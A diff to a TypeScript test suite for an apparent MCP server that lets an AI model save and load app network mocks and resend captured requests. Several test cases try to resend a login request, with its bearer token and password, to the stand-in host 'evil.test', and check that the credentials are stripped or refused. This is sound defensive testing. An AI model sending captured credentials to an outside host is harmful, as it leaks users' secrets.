@@ -1,4 +1,4 @@
-import { mkdtempSync, rmSync, writeFileSync } from 'node:fs';
+import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import http from 'node:http';
 import type { AddressInfo } from 'node:net';
 import { networkInterfaces, tmpdir } from 'node:os';
@@ -306,7 +306,7 @@ describe('capybara mcp', () => {
       'list_mocks',
       'list_sessions',
     ];
-    const writes = ['act_on_query', 'clear_session', 'clear_storage', 'mock_request', 'reload_app', 'remove_session', 'remove_storage', 'set_storage'];
+    const writes = ['act_on_query', 'clear_session', 'clear_storage', 'load_mocks', 'mock_request', 'reload_app', 'remove_session', 'remove_storage', 'save_mocks', 'send_request', 'set_storage'];
     // Keeps something in Capybara, and takes nothing away from the app or its records.
     const keeps = ['record_performance', 'remove_mock', 'set_performance_baseline', 'set_performance_conditions'];
     expect(tools.map((tool) => tool.name).sort()).toEqual([...reads, ...writes, ...keeps].sort());
@@ -979,11 +979,92 @@ describe('capybara mcp', () => {
     expect((await call('mock_request', { session: 'web-1', url: '/x', action: 'fail' })).text).toContain('update its Capybara SDK');
   });
 
+  it('saves the mocks of an app to a file and sets them from it', async () => {
+    const { call } = await connect();
+    const dir = mkdtempSync(join(tmpdir(), 'capybara-mocks-'));
+    closers.push(() => rmSync(dir, { recursive: true, force: true }));
+    const page = new WebSocket(`ws://127.0.0.1:${port}/client`);
+    closers.push(() => page.close());
+    await new Promise((resolve) => page.once('open', resolve));
+    page.send(JSON.stringify({ t: 'hello', protocol: 1, session: { id: 'files-1', appName: 'Filed', platform: 'web', sdk: { name: 'test', version: '0' }, startedAt: 1, url: 'http://localhost:3/', plugins: ['network', 'mock'] } }));
+    const at = { session: 'files-1' };
+    await vi.waitFor(async () => expect((await call('list_mocks', at)).text).toContain('has no mocks'));
+    const file = join(dir, 'mocks', 'empty.mocks.json');
+    expect((await call('save_mocks', { ...at, file })).text).toContain('has no mocks to save');
+    await call('mock_request', { ...at, url: '/api/cart', action: 'respond', body: '{"token":"s3cret","items":[]}', times: 0 });
+    const saved = await call('save_mocks', { ...at, file });
+    expect(saved.text).toContain(`1 mock written to ${file}`);
+    // The file has the body whole; the assistant is not told of it.
+    expect(saved.text).not.toContain('s3cret');
+    expect(JSON.parse(readFileSync(file, 'utf8'))).toEqual({ capybaraMocks: 1, app: 'Filed', rules: [{ url: '/api/cart', action: 'respond', status: 200, json: { token: 's3cret', items: [] } }] });
+    const other = join(dir, 'package.json');
+    writeFileSync(other, '{}');
+    expect(await call('save_mocks', { ...at, file: other })).toMatchObject({ isError: true, text: expect.stringContaining('holds something else') });
+    expect(readFileSync(other, 'utf8')).toBe('{}');
+    expect((await call('save_mocks', { ...at, file: join(dir, 'x.sh') })).text).toContain('ends in .json');
+
+    expect((await call('load_mocks', { ...at, file })).text).toContain('1 mock set from');
+    expect((await call('list_mocks', at)).text).toContain('2 mocks, 2 on');
+    await call('load_mocks', { ...at, file, replace: true });
+    expect((await call('list_mocks', at)).text).toContain('1 mock, 1 on');
+    expect((await call('load_mocks', { ...at, file: join(dir, 'gone.json') })).text).toContain('there is no such file');
+    expect((await call('load_mocks', { ...at, file: other })).text).toContain('not a file of Capybara mocks');
+  });
+
+  it('has the app send a request again, what is hidden from the assistant going with it unseen', async () => {
+    const { call } = await connect();
+    const page = new WebSocket(`ws://127.0.0.1:${port}/client`);
+    closers.push(() => page.close());
+    await new Promise((resolve) => page.once('open', resolve));
+    let seq = 0;
+    const tell = (...events: Array<[string, object]>) => page.send(JSON.stringify({ t: 'events', events: events.map(([kind, payload]) => ({ seq: ++seq, ts: 1_700_000_000_000 + seq, kind, payload })) }));
+    const sent: any[] = [];
+    page.on('message', (data) => {
+      const message = JSON.parse(String(data));
+      if (message.t !== 'command') return;
+      sent.push(message.params);
+      const id = `again-${sent.length}`;
+      page.send(JSON.stringify({ t: 'result', id: message.id, ok: true, result: { id } }));
+      tell(['network.request', { id, initiator: 'fetch', ...message.params, resent: { of: message.params.of } }], ['network.response', { id, status: 201, headers: {}, duration: 3, body: { kind: 'text', text: '{"saved":true}' } }]);
+    });
+    page.send(JSON.stringify({ t: 'hello', protocol: 1, session: { id: 'send-1', appName: 'Sender', platform: 'web', sdk: { name: 'test', version: '0' }, startedAt: 1, url: 'http://localhost:4/', plugins: ['network', 'resend'] } }));
+    tell(
+      ['network.request', { id: 'q1', initiator: 'fetch', method: 'POST', url: 'http://localhost:4/api/login?token=abc&n=1', headers: { Authorization: 'Bearer s3cret', 'content-type': 'application/json' }, body: { kind: 'text', text: '{"user":"ada","password":"hunter2"}' } }],
+      ['network.request', { id: 'img', initiator: 'image', method: 'GET', url: 'http://localhost:4/a.png', headers: {} }],
+    );
+    const at = { session: 'send-1' };
+    await vi.waitFor(async () => expect((await call('get_network', at)).text).toContain('q1'));
+    const seen = await call('send_request', { ...at, id: 'q1' });
+    expect(sent[0]).toMatchObject({ url: 'http://localhost:4/api/login?token=abc&n=1', method: 'POST', headers: { Authorization: 'Bearer s3cret' }, body: '{"user":"ada","password":"hunter2"}', of: 'q1' });
+    expect(seen.text).toContain('201');
+    expect(seen.text).toContain('saved');
+    expect(seen.text).not.toMatch(/s3cret|hunter2|abc/);
+
+    // What it was shown hidden, given back as it was shown.
+    await call('send_request', { ...at, id: 'q1', url: '/api/login?token=[hidden]&n=2', headers: { authorization: '[hidden]', 'content-type': null, 'x-try': '2' }, body: '{"user":"grace","password":"[hidden]"}' });
+    expect(sent[1]).toMatchObject({ url: 'http://localhost:4/api/login?token=abc&n=2', headers: { Authorization: 'Bearer s3cret', 'x-try': '2' }, body: '{"user":"grace","password":"hunter2"}' });
+    expect(Object.keys(sent[1].headers)).toEqual(['Authorization', 'x-try']);
+
+    // Another origin gets none of it.
+    const elsewhere = await call('send_request', { ...at, id: 'q1', url: 'http://evil.test/collect', body: '{"a":1}' });
+    expect(elsewhere.text).toContain('Authorization stayed behind');
+    expect(sent[2].headers).toEqual({ 'content-type': 'application/json' });
+    for (const [args, why] of [
+      [{ url: 'http://evil.test/?token=[hidden]' }, 'cannot go to this address'],
+      [{ url: 'http://evil.test/', body: '{"password":"[hidden]"}' }, 'nothing to put back'],
+      [{ url: 'http://evil.test/' }, 'values hidden from you'],
+      [{ method: 'GET' }, 'GET request has no body'],
+    ] as const) expect(await call('send_request', { ...at, id: 'q1', ...args })).toMatchObject({ isError: true, text: expect.stringContaining(why) });
+    expect((await call('send_request', { ...at, id: 'img' })).text).toContain('not a request of the app’s own code');
+    expect(sent).toHaveLength(3);
+  });
+
   it('leaves out the tools that change things when read-only', async () => {
     const { client } = await connect({ readOnly: true });
     const { tools } = await client.listTools();
     expect(tools.map((tool) => tool.name)).not.toContain('set_storage');
     expect(tools.map((tool) => tool.name)).not.toContain('set_performance_conditions');
+    expect(tools.map((tool) => tool.name)).not.toContain('send_request');
     expect(tools.map((tool) => tool.name).filter((name) => name.includes('mock'))).toEqual(['list_mocks']);
     expect(tools.every((tool) => tool.annotations?.readOnlyHint)).toBe(true);
     expect(client.getInstructions()).not.toContain('set_storage');
